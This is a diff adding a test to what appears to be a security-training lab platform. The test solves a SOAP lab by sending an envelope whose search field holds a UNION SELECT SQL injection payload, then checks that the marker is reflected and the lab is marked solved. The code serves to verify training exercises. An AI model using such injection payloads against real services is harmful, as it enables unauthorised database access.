@@ -40,3 +40,19 @@ def test_an_api_lab_is_solved_through_the_shop_port():
                                                             "csrf_token": csrf(shop, f"{SHOP}/account/login")})
     assert status == 302 and re.search(r"/admin", headers.get("Location", ""))
     assert get_json(f"{ACADEMY}/labs/REST-06/status.json")["solved"]
+
+
+def test_a_soap_lab_is_solved_through_the_shop_port():
+    shop, _ = launch("SOAP-02")
+    status, headers, body = shop.get(f"{SHOP}/soap/InventoryService?wsdl")
+    assert status == 200 and headers["Content-Type"].startswith("text/xml") and b"/__solve/" not in body
+    page = Browser().get(f"{ACADEMY}/labs/SOAP-02")[2].decode()
+    inst_marker = re.search(r"Marker string</dt><dd><code>([^<]+)</code>", page).group(1)  # shown on the lab page
+    envelope = ('<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" '
+                'xmlns:inv="urn:nexamart:supplier:inventory:2024"><soap:Body><inv:Search><inv:term>'
+                f"zzz' UNION SELECT '{inst_marker}',NULL,NULL--</inv:term></inv:Search></soap:Body></soap:Envelope>")
+    status, headers, body = shop.request(f"{SHOP}/soap/InventoryService", envelope.encode(),
+                                         {"Content-Type": "text/xml; charset=utf-8",
+                                          "SOAPAction": '"urn:nexamart:supplier:inventory:2024#SearchArchive"'}, "POST")
+    assert status == 200 and inst_marker.encode() in body
+    assert get_json(f"{ACADEMY}/labs/SOAP-02/status.json")["solved"]
